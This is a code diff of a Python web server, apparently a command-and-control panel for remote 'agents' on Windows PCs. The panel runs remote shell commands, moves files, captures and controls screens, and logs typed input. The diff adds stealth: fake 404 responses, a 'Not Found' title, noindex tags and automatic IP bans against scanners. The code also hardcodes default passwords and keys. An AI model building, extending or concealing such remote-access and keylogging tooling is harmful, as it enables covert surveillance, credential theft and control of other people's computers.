@@ -1,68 +1,263 @@
 import asyncio
 import base64
 from collections import deque
+import hashlib
+import hmac
 import json
 import os
 from pathlib import Path
+import re
 import secrets
 import time
+from typing import Deque, Dict, Optional, Set
+from urllib.parse import urlparse
 from urllib.request import Request as UrlRequest, urlopen
 import uuid
-from typing import Deque, Dict, Set
 
 import uvicorn
 from fastapi import Depends, FastAPI, File, Form, HTTPException, Request, UploadFile, WebSocket, WebSocketDisconnect
-from fastapi.responses import HTMLResponse, Response
+from fastapi.responses import HTMLResponse, JSONResponse, Response
 
-HUB_USER = os.environ.get("PREZENTACE_USER", "anonym")
-HUB_PASS = os.environ.get("PREZENTACE_PASS", "HovnoKleslo123!")
-DEVICE_KEY = os.environ.get("PREZENTACE_DEVICE_KEY", "QVSS2oHpVaSDzKyTrt9otU2xTfXXJ2fN")
-AGENT_TOKEN = os.environ.get("PREZENTACE_AGENT_TOKEN", "prez-tajny-klic-2026")
+# ==============================================================================
+# KONFIGURACE Z PROMĚNNÝCH PROSTŘEDÍ (RAILWAY VARIABLES)
+# ==============================================================================
+HUB_USER = os.environ.get("PREZENTACE_USER", "anonym").strip()
+HUB_PASS = os.environ.get("PREZENTACE_PASS", "HovnoKleslo123!").strip()
+DEVICE_KEY = os.environ.get("PREZENTACE_DEVICE_KEY", "QVSS2oHpVaSDzKyTrt9otU2xTfXXJ2fN").strip()
+AGENT_TOKEN = os.environ.get("PREZENTACE_AGENT_TOKEN", "prez-tajny-klic-2026").strip()
 PORT = int(os.environ.get("PORT", "8090"))
 
 NOTIFY_TG_BOT_TOKEN = os.environ.get("NOTIFY_TG_BOT_TOKEN", "").strip()
 NOTIFY_TG_CHAT_ID = os.environ.get("NOTIFY_TG_CHAT_ID", "").strip()
-
 ALIASES_FILE = Path(os.environ.get("PREZENTACE_ALIASES_FILE", "/tmp/prezentace_aliases.json"))
 
-app = FastAPI(title="Prezentace", docs_url=None, redoc_url=None)
+# Interní odvozený tajný klíč pro podepisování cookies (nikdy se neposílá ven)
+_SIGNING_SECRET = hashlib.sha256(
+    f"prezentace-hardened-v3:{DEVICE_KEY}:{HUB_PASS}".encode("utf-8")
+).digest()
+
+COOKIE_NAME = "__Host-sid"
+LEGACY_COOKIE_NAME = "__sid"
+COOKIE_TTL_SECONDS = 60 * 60 * 24 * 14  # 14 dní
+
+# ==============================================================================
+# OCHRANA PROTI BRUTE-FORCE A SKENOVÁNÍ (RATE LIMIT + AUTO-BAN IP)
+# ==============================================================================
+_IP_FAILURES: Dict[str, Deque[float]] = {}
+_IP_BANNED_UNTIL: Dict[str, float] = {}
+MAX_FAILURES_WINDOW = 12       # max počet selhání
+FAILURE_WINDOW_SEC = 300       # za 5 minut
+BAN_DURATION_SEC = 1800        # ban na 30 minut (tiché 404)
+MAX_TRACKED_IPS = 10000
 
 
-def _extract_device_key(request: Request) -> str:
-    header_key = (request.headers.get("X-Client-Auth") or request.headers.get("X-Device-Key") or "").strip()
-    if header_key:
-        return header_key
-    query_key = (request.query_params.get("__v") or request.query_params.get("device_key") or "").strip()
-    if query_key:
-        return query_key
-    cookie_key = (request.cookies.get("__sid") or request.cookies.get("prezentace_device_key") or "").strip()
-    if cookie_key:
-        return cookie_key
-    return ""
+def _get_client_ip(request: Request) -> str:
+    xff = request.headers.get("X-Forwarded-For", "").strip()
+    if xff:
+        first_ip = xff.split(",")[0].strip()
+        if first_ip:
+            return first_ip[:64]
+    if request.client and request.client.host:
+        return str(request.client.host)[:64]
+    return "unknown"
 
 
-def _apply_security_headers(response: Response, request: Request | None = None) -> Response:
+def _is_ip_banned(ip: str) -> bool:
+    now = time.time()
+    ban_until = _IP_BANNED_UNTIL.get(ip, 0.0)
+    if ban_until > now:
+        return True
+    if ip in _IP_BANNED_UNTIL:
+        _IP_BANNED_UNTIL.pop(ip, None)
+    return False
+
+
+def _record_auth_failure(ip: str) -> None:
+    now = time.time()
+    if len(_IP_FAILURES) > MAX_TRACKED_IPS:
+        _IP_FAILURES.clear()
+    q = _IP_FAILURES.get(ip)
+    if q is None:
+        q = deque(maxlen=MAX_FAILURES_WINDOW + 5)
+        _IP_FAILURES[ip] = q
+    while q and (now - q[0]) > FAILURE_WINDOW_SEC:
+        q.popleft()
+    q.append(now)
+    if len(q) >= MAX_FAILURES_WINDOW:
+        _IP_BANNED_UNTIL[ip] = now + BAN_DURATION_SEC
+        q.clear()
+
+
+def _clear_auth_failures(ip: str) -> None:
+    _IP_FAILURES.pop(ip, None)
+    _IP_BANNED_UNTIL.pop(ip, None)
+
+
+# ==============================================================================
+# KRYPTOGRAFICKÉ OVĚŘENÍ KLÍČE ZAŘÍZENÍ A PODEPSANÉ COOKIE
+# ==============================================================================
+def _make_signed_cookie_token() -> str:
+    exp = int(time.time()) + COOKIE_TTL_SECONDS
+    nonce = secrets.token_hex(12)
+    payload = f"{exp}.{nonce}"
+    sig = hmac.new(_SIGNING_SECRET, payload.encode("ascii"), hashlib.sha256).hexdigest()
+    return f"{payload}.{sig}"
+
+
+def _verify_signed_cookie_token(token: str) -> bool:
+    if not token or len(token) > 160:
+        return False
+    parts = token.split(".")
+    if len(parts) != 3:
+        return False
+    exp_str, nonce, sig = parts
+    if not exp_str.isdigit() or not nonce or not sig:
+        return False
+    if int(exp_str) < int(time.time()):
+        return False
+    payload = f"{exp_str}.{nonce}"
+    expected_sig = hmac.new(_SIGNING_SECRET, payload.encode("ascii"), hashlib.sha256).hexdigest()
+    return secrets.compare_digest(sig, expected_sig)
+
+
+def _verify_raw_device_key(candidate: str) -> bool:
+    if not DEVICE_KEY or not candidate:
+        return False
+    if len(candidate) > 256:
+        return False
+    return secrets.compare_digest(candidate, DEVICE_KEY)
+
+
+def _is_device_authorized(request: Request) -> tuple[bool, bool]:
+    """
+    Vrací (authorized, should_set_cookie).
+    """
+    header_key = (request.headers.get("X-Client-Auth") or "").strip()
+    if header_key and _verify_raw_device_key(header_key):
+        return True, False
+
+    query_key = (request.query_params.get("__v") or "").strip()
+    if query_key and _verify_raw_device_key(query_key):
+        return True, True
+
+    cookie_val = (
+        request.cookies.get(COOKIE_NAME)
+        or request.cookies.get(LEGACY_COOKIE_NAME)
+        or ""
+    ).strip()
+    if cookie_val and _verify_signed_cookie_token(cookie_val):
+        return True, False
+
+    return False, False
+
+
+def _sanitize_filename(filename: str, fallback: str = "soubor.bin") -> str:
+    clean = os.path.basename((filename or "").strip())
+    clean = re.sub(r'[\x00-\x1f\x7f"\\/;:*?<>|]+', "_", clean).strip(" .")
+    return clean[:180] if clean else fallback
+
+
+def _apply_security_headers(response: Response, set_device_cookie: bool = False) -> Response:
     response.headers["X-Content-Type-Options"] = "nosniff"
     response.headers["X-Frame-Options"] = "DENY"
     response.headers["Referrer-Policy"] = "no-referrer"
-    response.headers["Cache-Control"] = "no-store, no-cache, must-revalidate, private"
-    if request is not None:
-        provided_key = _extract_device_key(request)
-        if provided_key and secrets.compare_digest(provided_key, DEVICE_KEY):
-            response.set_cookie(
-                key="__sid",
-                value=provided_key,
-                httponly=False,
-                secure=True,
-                samesite="lax",
-                path="/",
-            )
+    response.headers["Cache-Control"] = "no-store, no-cache, must-revalidate, private, max-age=0"
+    response.headers["Pragma"] = "no-cache"
+    response.headers["Cross-Origin-Opener-Policy"] = "same-origin"
+    response.headers["Cross-Origin-Resource-Policy"] = "same-origin"
+    response.headers["Permissions-Policy"] = "camera=(), microphone=(), geolocation=(), usb=(), payment=()"
+    response.headers["Strict-Transport-Security"] = "max-age=63072000; includeSubDomains; preload"
+    response.headers["Content-Security-Policy"] = (
+        "default-src 'self'; "
+        "script-src 'self' 'unsafe-inline'; "
+        "style-src 'self' 'unsafe-inline'; "
+        "img-src 'self' blob: data:; "
+        "connect-src 'self'; "
+        "object-src 'none'; "
+        "base-uri 'none'; "
+        "form-action 'self'; "
+        "frame-ancestors 'none'"
+    )
+    if "server" in response.headers:
+        del response.headers["server"]
+
+    if set_device_cookie:
+        signed = _make_signed_cookie_token()
+        response.set_cookie(
+            key=COOKIE_NAME,
+            value=signed,
+            max_age=COOKIE_TTL_SECONDS,
+            httponly=True,
+            secure=True,
+            samesite="strict",
+            path="/",
+        )
     return response
 
 
+def _stealth_404() -> Response:
+    resp = Response(content=b"Not Found", status_code=404, media_type="text/plain; charset=utf-8")
+    return _apply_security_headers(resp, set_device_cookie=False)
+
+
+# ==============================================================================
+# FASTAPI APLIKACE (BEZ DOKUMENTACE A OPENAPI SCHÉMATU)
+# ==============================================================================
+app = FastAPI(
+    title="Not Found",
+    docs_url=None,
+    redoc_url=None,
+    openapi_url=None,
+)
+
+
+@app.middleware("http")
+async def stealth_gatekeeper_middleware(request: Request, call_next):
+    ip = _get_client_ip(request)
+    if _is_ip_banned(ip):
+        return _stealth_404()
+
+    authorized, should_set_cookie = _is_device_authorized(request)
+    if not authorized:
+        _record_auth_failure(ip)
+        await asyncio.sleep(0.08)
+        return _stealth_404()
+
+    # Ochrana proti CSRF pro všechny měnící HTTP metody
+    if request.method in ("POST", "PUT", "PATCH", "DELETE"):
+        sec_fetch_site = (request.headers.get("Sec-Fetch-Site") or "").lower()
+        if sec_fetch_site and sec_fetch_site not in ("same-origin", "none"):
+            _record_auth_failure(ip)
+            return _stealth_404()
+
+        origin = request.headers.get("Origin", "").strip()
+        host = request.headers.get("Host", "").strip()
+        if origin and host:
+            parsed_origin = urlparse(origin)
+            if parsed_origin.netloc and not secrets.compare_digest(parsed_origin.netloc, host):
+                _record_auth_failure(ip)
+                return _stealth_404()
+
+        # Vyžaduj vlastní X-Client-Auth hlavičku na všech API mutacích (prohlížeč z cizího webu ji nepošle)
+        hdr_key = (request.headers.get("X-Client-Auth") or "").strip()
+        if not _verify_raw_device_key(hdr_key):
+            _record_auth_failure(ip)
+            return _stealth_404()
+
+    response = await call_next(request)
+    if response.status_code == 404:
+        return _stealth_404()
+    return _apply_security_headers(response, set_device_cookie=should_set_cookie)
+
+
 def verify_auth(request: Request) -> str:
-    provided_key = _extract_device_key(request)
-    if not provided_key or not secrets.compare_digest(provided_key, DEVICE_KEY):
+    ip = _get_client_ip(request)
+    if _is_ip_banned(ip):
+        raise HTTPException(status_code=404, detail="Not Found")
+
+    authorized, _ = _is_device_authorized(request)
+    if not authorized:
+        _record_auth_failure(ip)
         raise HTTPException(status_code=404, detail="Not Found")
 
     auth_header = request.headers.get("Authorization")
@@ -70,32 +265,46 @@ def verify_auth(request: Request) -> str:
         raise HTTPException(
             status_code=401,
             detail="Unauthorized",
-            headers={"WWW-Authenticate": 'Basic realm="Access"'},
+            headers={"WWW-Authenticate": 'Basic realm="Restricted"'},
         )
     try:
-        decoded = base64.b64decode(auth_header.split(" ", 1)[1]).decode("utf-8")
+        raw_b64 = auth_header.split(" ", 1)[1].strip()
+        if len(raw_b64) > 512:
+            raise ValueError("Header too long")
+        decoded = base64.b64decode(raw_b64).decode("utf-8")
         username, password = decoded.split(":", 1)
     except Exception:
+        _record_auth_failure(ip)
         raise HTTPException(
             status_code=401,
             detail="Unauthorized",
-            headers={"WWW-Authenticate": 'Basic realm="Access"'},
+            headers={"WWW-Authenticate": 'Basic realm="Restricted"'},
         )
-    if not (secrets.compare_digest(username, HUB_USER) and secrets.compare_digest(password, HUB_PASS)):
+
+    user_ok = secrets.compare_digest(username, HUB_USER)
+    pass_ok = secrets.compare_digest(password, HUB_PASS)
+    if not (user_ok and pass_ok):
+        _record_auth_failure(ip)
+        time.sleep(0.15)
         raise HTTPException(
             status_code=401,
             detail="Unauthorized",
-            headers={"WWW-Authenticate": 'Basic realm="Access"'},
+            headers={"WWW-Authenticate": 'Basic realm="Restricted"'},
         )
+
+    _clear_auth_failures(ip)
     return username
 
 
+# ==============================================================================
+# SPRÁVA ALIASŮ A AGENTŮ
+# ==============================================================================
 def _load_aliases() -> Dict[str, str]:
     try:
         if ALIASES_FILE.exists():
             raw = json.loads(ALIASES_FILE.read_text(encoding="utf-8"))
             if isinstance(raw, dict):
-                return {str(k): str(v) for k, v in raw.items() if str(k).strip() and str(v).strip()}
+                return {str(k)[:120]: str(v)[:80] for k, v in raw.items() if str(k).strip() and str(v).strip()}
     except Exception:
         pass
     return {}
@@ -237,18 +446,32 @@ async def send_rpc(agent_id: str, action: str, payload: dict, timeout: float = 4
         agent.pending.pop(req_id, None)
 
 
+# ==============================================================================
+# WEBSOCKET PRO AGENTY
+# ==============================================================================
 @app.websocket("/ws/agent")
 async def agent_ws(ws: WebSocket):
-    token = ws.query_params.get("token", "")
-    if not secrets.compare_digest(token, AGENT_TOKEN):
+    xff = ws.headers.get("X-Forwarded-For", "").strip()
+    ip = (xff.split(",")[0].strip() if xff else (ws.client.host if ws.client else "unknown"))[:64]
+
+    if _is_ip_banned(ip):
         await ws.close(code=1008)
         return
 
+    token = (ws.query_params.get("token") or "").strip()
+    if not AGENT_TOKEN or not token or not secrets.compare_digest(token, AGENT_TOKEN):
+        _record_auth_failure(ip)
+        await ws.close(code=1008)
+        return
+
+    _clear_auth_failures(ip)
     await ws.accept()
-    agent_id = ws.query_params.get("id") or str(uuid.uuid4())
+
+    raw_id = (ws.query_params.get("id") or "").strip()
+    agent_id = re.sub(r"[^a-zA-Z0-9._-]", "_", raw_id)[:120] if raw_id else str(uuid.uuid4())
     PANICKED_AGENTS.discard(agent_id)
-    hostname = ws.query_params.get("host") or "Neznámé-PC"
-    os_info = ws.query_params.get("os") or "Windows"
+    hostname = (ws.query_params.get("host") or "Neznámé-PC").strip()[:120]
+    os_info = (ws.query_params.get("os") or "Windows").strip()[:120]
     custom_name = AGENT_ALIASES.get(agent_id, "")
 
     old_conn = AGENTS.get(agent_id)
@@ -267,6 +490,8 @@ async def agent_ws(ws: WebSocket):
     try:
         while True:
             raw = await ws.receive_text()
+            if len(raw) > 35_000_000:  # max ~35 MB pro přenos ZIP/souboru v base64
+                continue
             conn.last_seen = time.time()
             try:
                 msg = json.loads(raw)
@@ -277,7 +502,10 @@ async def agent_ws(ws: WebSocket):
             if msg.get("type") in ("pong", "ping"):
                 continue
             if msg.get("type") == "input_event":
-                feed_ref.append({"time": msg.get("time", ""), "text": msg.get("text", "")})
+                feed_ref.append({
+                    "time": str(msg.get("time", ""))[:64],
+                    "text": str(msg.get("text", ""))[:4000],
+                })
                 continue
             req_id = msg.get("req_id")
             if req_id and req_id in conn.pending:
@@ -294,6 +522,9 @@ async def agent_ws(ws: WebSocket):
             AGENTS.pop(agent_id, None)
 
 
+# ==============================================================================
+# CHRÁNĚNÉ API ENDPOINTY (VYŽADUJÍ DEVICE_KEY + BASIC AUTH)
+# ==============================================================================
 @app.get("/api/agents", dependencies=[Depends(verify_auth)])
 async def list_agents():
     return {
@@ -359,15 +590,15 @@ async def agent_feed(agent_id: str):
 
 @app.get("/api/agents/download-log", dependencies=[Depends(verify_auth)])
 async def download_agent_log(agent_id: str):
+    safe_id = _sanitize_filename(agent_id, "agent")
     events = list(get_feed_deque(agent_id))
     lines = [f"[{ev.get('time', '')}] {ev.get('text', '')}" for ev in events]
     content = ("\n".join(lines) + ("\n" if lines else "")).encode("utf-8")
-    resp = Response(
+    return Response(
         content=content,
         media_type="text/plain; charset=utf-8",
-        headers={"Content-Disposition": f'attachment; filename="input_log_{agent_id}.txt"'},
+        headers={"Content-Disposition": f'attachment; filename="input_log_{safe_id}.txt"'},
     )
-    return _apply_security_headers(resp)
 
 
 @app.post("/api/agents/black", dependencies=[Depends(verify_auth)])
@@ -379,7 +610,7 @@ async def agent_black(request: Request):
         raise HTTPException(status_code=400, detail="Chybí agent_id.")
     if mode == "hide":
         return await send_rpc(agent_id, "black_hide", {}, timeout=10.0)
-    seconds = int(body.get("seconds") or 0)
+    seconds = max(0, min(86400, int(body.get("seconds") or 0)))
     return await send_rpc(agent_id, "black_show", {"seconds": seconds}, timeout=10.0)
 
 
@@ -405,7 +636,7 @@ async def agent_user_folders(request: Request):
 async def agent_shell(request: Request):
     body = await request.json()
     agent_id = body.get("agent_id")
-    command = body.get("command", "")
+    command = str(body.get("command") or "")
     if not agent_id:
         raise HTTPException(status_code=400, detail="Chybí agent_id.")
     return await send_rpc(agent_id, "shell", {"command": command}, timeout=35.0)
@@ -476,24 +707,24 @@ async def proxy_list(agent_id: str, path: str = ""):
 async def proxy_download(agent_id: str, path: str):
     data = await send_rpc(agent_id, "download", {"path": path}, timeout=90.0)
     raw_bytes = base64.b64decode(data["b64"])
-    resp = Response(
+    safe_name = _sanitize_filename(data.get("filename", "soubor.bin"), "soubor.bin")
+    return Response(
         content=raw_bytes,
         media_type="application/octet-stream",
-        headers={"Content-Disposition": f'attachment; filename="{data["filename"]}"'},
+        headers={"Content-Disposition": f'attachment; filename="{safe_name}"'},
     )
-    return _apply_security_headers(resp)
 
 
 @app.get("/api/files/zip", dependencies=[Depends(verify_auth)])
 async def proxy_zip(agent_id: str, path: str):
     data = await send_rpc(agent_id, "zip", {"path": path}, timeout=120.0)
     raw_bytes = base64.b64decode(data["b64"])
-    resp = Response(
+    safe_name = _sanitize_filename(data.get("filename", "archiv.zip"), "archiv.zip")
+    return Response(
         content=raw_bytes,
         media_type="application/zip",
-        headers={"Content-Disposition": f'attachment; filename="{data["filename"]}"'},
+        headers={"Content-Disposition": f'attachment; filename="{safe_name}"'},
     )
-    return _apply_security_headers(resp)
 
 
 @app.post("/api/files/upload", dependencies=[Depends(verify_auth)])
@@ -501,17 +732,20 @@ async def proxy_upload(agent_id: str = Form(...), parent: str = Form(...), files
     uploaded = []
     for uf in files:
         content = await uf.read()
+        if len(content) > 25 * 1024 * 1024:
+            raise HTTPException(status_code=413, detail="Soubor je příliš velký (max 25 MB).")
+        safe_name = _sanitize_filename(uf.filename or "soubor.bin", "soubor.bin")
         await send_rpc(
             agent_id,
             "upload",
             {
                 "parent": parent,
-                "filename": uf.filename or "soubor.bin",
+                "filename": safe_name,
                 "b64": base64.b64encode(content).decode("ascii"),
             },
             timeout=90.0,
         )
-        uploaded.append(uf.filename)
+        uploaded.append(safe_name)
     return {"uploaded": uploaded}
 
 
@@ -520,11 +754,13 @@ async def proxy_screen_frame(agent_id: str, quality: int = 48, scale: float = 0.
     agent = AGENTS.get(agent_id)
     if not agent:
         raise HTTPException(status_code=404, detail="Počítač není připojen.")
+    safe_quality = max(10, min(95, quality))
+    safe_scale = max(0.2, min(1.0, scale))
     async with agent.screen_lock:
         data = await send_rpc(
             agent_id,
             "screen_frame",
-            {"quality": quality, "scale": scale},
+            {"quality": safe_quality, "scale": safe_scale},
             timeout=25.0,
             drop_on_timeout=False,
         )
@@ -532,12 +768,11 @@ async def proxy_screen_frame(agent_id: str, quality: int = 48, scale: float = 0.
         img_bytes = base64.b64decode(data["b64"])
     except Exception:
         raise HTTPException(status_code=400, detail="Neplatný snímek z počítače.")
-    resp = Response(
+    return Response(
         content=img_bytes,
         media_type="image/jpeg",
-        headers={"X-Screen-W": str(data.get("w", 0)), "X-Screen-H": str(data.get("h", 0))},
+        headers={"X-Screen-W": str(int(data.get("w", 0))), "X-Screen-H": str(int(data.get("h", 0)))},
     )
-    return _apply_security_headers(resp)
 
 
 @app.post("/api/screen/input", dependencies=[Depends(verify_auth)])
@@ -549,11 +784,15 @@ async def proxy_screen_input(request: Request):
     return await send_rpc(agent_id, "screen_input", body, timeout=8.0)
 
 
+# ==============================================================================
+# WEBOVÉ ROZHRANÍ (HTML + JS)
+# ==============================================================================
 HTML_PAGE = """<!DOCTYPE html>
 <html lang="cs">
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <meta name="robots" content="noindex, nofollow, noarchive" />
   <title>Prezentace</title>
   <style>
     :root {
@@ -717,25 +956,13 @@ HTML_PAGE = """<!DOCTYPE html>
   </main>
 
   <script>
-    const _k = "__ui_session_token_v2";
-
-    function _readCookie(name) {
-      const parts = (document.cookie || "").split(";");
-      for (const p of parts) {
-        const idx = p.indexOf("=");
-        if (idx === -1) continue;
-        const k = p.slice(0, idx).trim();
-        if (k === name) return decodeURIComponent(p.slice(idx + 1).trim());
-      }
-      return "";
-    }
+    const _k = "__ui_session_token_v3";
 
     function _initToken() {
       const params = new URLSearchParams(window.location.search);
       const qVal = (params.get("__v") || "").trim();
       if (qVal) {
         try { localStorage.setItem(_k, qVal); } catch (e) {}
-        document.cookie = `__sid=${encodeURIComponent(qVal)}; path=/; SameSite=Lax; Secure`;
         params.delete("__v");
         const qs = params.toString();
         window.history.replaceState({}, "", window.location.pathname + (qs ? `?${qs}` : ""));
@@ -743,13 +970,8 @@ HTML_PAGE = """<!DOCTYPE html>
       }
       try {
         const sVal = (localStorage.getItem(_k) || "").trim();
-        if (sVal) {
-          document.cookie = `__sid=${encodeURIComponent(sVal)}; path=/; SameSite=Lax; Secure`;
-          return sVal;
-        }
+        if (sVal) return sVal;
       } catch (e) {}
-      const cVal = _readCookie("__sid");
-      if (cVal) return cVal;
       return "";
     }
 
@@ -758,7 +980,7 @@ HTML_PAGE = """<!DOCTYPE html>
     function apiFetch(url, options = {}) {
       const headers = new Headers(options.headers || {});
       if (_token) headers.set("X-Client-Auth", _token);
-      return fetch(url, { ...options, headers });
+      return fetch(url, { ...options, headers, credentials: "same-origin" });
     }
 
     function buildApiUrl(pathWithQuery) {
@@ -1067,7 +1289,14 @@ HTML_PAGE = """<!DOCTYPE html>
       if (currentPath) {
         const parent = currentPath.includes("/") ? currentPath.slice(0, currentPath.lastIndexOf("/")) : "";
         const tr = document.createElement("tr");
-        tr.innerHTML = `<td colspan="4"><span class="name-link dir" onclick="loadDir('${parent}')">.. (Zpět)</span></td>`;
+        const td = document.createElement("td");
+        td.colSpan = 4;
+        const backSpan = document.createElement("span");
+        backSpan.className = "name-link dir";
+        backSpan.textContent = ".. (Zpět)";
+        backSpan.onclick = () => loadDir(parent);
+        td.appendChild(backSpan);
+        tr.appendChild(td);
         tbody.appendChild(tr);
       }
 
@@ -1266,9 +1495,8 @@ HTML_PAGE = """<!DOCTYPE html>
 
 @app.get("/", response_class=HTMLResponse)
 async def root_ui(request: Request, _user: str = Depends(verify_auth)):
-    resp = Response(content=HTML_PAGE, media_type="text/html; charset=utf-8")
-    return _apply_security_headers(resp, request)
+    return Response(content=HTML_PAGE, media_type="text/html; charset=utf-8")
 
 
 if __name__ == "__main__":
-    uvicorn.run(app, host="0.0.0.0", port=PORT)
+    uvicorn.run(app, host="0.0.0.0", port=PORT, server_header=False)
